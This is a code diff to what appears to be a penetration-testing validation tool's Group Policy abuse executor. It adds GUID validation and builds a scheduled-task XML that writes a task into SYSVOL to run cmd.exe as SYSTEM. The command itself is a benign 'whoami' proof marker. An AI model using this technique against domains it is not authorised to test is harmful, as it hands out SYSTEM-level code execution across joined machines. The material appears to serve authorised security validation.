@@ -74,6 +74,8 @@ from .. import netresolve
 import re
 import secrets
 import time
+import uuid
+from datetime import datetime, timezone
 from pathlib import Path
 from typing import Any, Optional
 
@@ -95,6 +97,16 @@ _RE_GPO_VERSION_SET_OK = re.compile(
 # Numeric-extraction only (not a success/failure marker) -- parses a bloodyAD
 # attribute-read's echoed value, same spirit as acl_common.py's _RE_OWNER_VALUE.
 _RE_GPO_VERSION_VALUE = re.compile(r"versionNumber\s*[:=]\s*(-?\d+)", re.I)
+_GUID = re.compile(
+    r"(?:\{[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-"
+    r"[0-9a-fA-F]{4}-[0-9a-fA-F]{12}\}|"
+    r"[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-"
+    r"[0-9a-fA-F]{4}-[0-9a-fA-F]{12})\Z"
+)
+
+
+def _validate_gpo_guid(value: Any) -> Optional[str]:
+    return None if isinstance(value, str) and _GUID.fullmatch(value) else "must be a GPO GUID"
 
 # A minimal, structurally-valid empty ScheduledTasks.xml -- restored in place
 # of a baseline that never existed, so rollback always leaves SYSVOL holding a
@@ -141,12 +153,21 @@ def _bloodyad_auth_argv(cfg, dc: str) -> list[str]:
 
 def _task_xml(marker: str) -> bytes:
     """A harmless, uniquely-marked proof task -- never a real payload."""
+    name = f"t3_gpo_abuse_{marker}"
+    uid = "{" + str(uuid.uuid5(uuid.NAMESPACE_OID, name)).upper() + "}"
+    changed = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S")
     return (
+        '<?xml version="1.0" encoding="utf-8"?>'
         '<ScheduledTasks clsid="{CC63F200-7309-4ba0-B154-A71CD118DBCC}">'
-        '<ImmediateTaskV2 clsid="{9756CCD6-41D8-4387-99CD-E29E29A27D39}" '
-        f'name="t3_gpo_abuse_{marker}" image="0">'
-        '<Properties action="C" name="t3_gpo_abuse" runAs="NT AUTHORITY\\SYSTEM">'
-        '<Task version="1.2"><Actions Context="Author"><Exec>'
+        '<ImmediateTaskV2 clsid="{9756B581-76EC-4169-9AFC-0CA8D43ADB5F}" '
+        f'name="{name}" image="2" changed="{changed}" uid="{uid}">'
+        f'<Properties action="C" name="{name}" runAs="NT AUTHORITY\\SYSTEM" '
+        'logonType="ServiceAccount">'
+        '<Task version="1.2"><Principals><Principal id="Author">'
+        '<UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType>'
+        '<RunLevel>HighestAvailable</RunLevel></Principal></Principals>'
+        '<Settings><Enabled>true</Enabled></Settings>'
+        '<Actions Context="Author"><Exec>'
         '<Command>cmd.exe</Command>'
         f'<Arguments>/c whoami &gt; C:\\Windows\\Temp\\t3_gpo_abuse_{marker}.txt'
         '</Arguments></Exec></Actions></Task></Properties></ImmediateTaskV2>'
@@ -186,6 +207,7 @@ class GpoAbuseExecutor(ValidationExecutor):
                 recommended=entity.get("gpo_guid") or "",
                 rationale="The GPO identifier of the aranum ACL finding.",
                 required=True,
+                validator=_validate_gpo_guid,
             ),
             ParamSpec(
                 name="dc_host", kind="target_host",
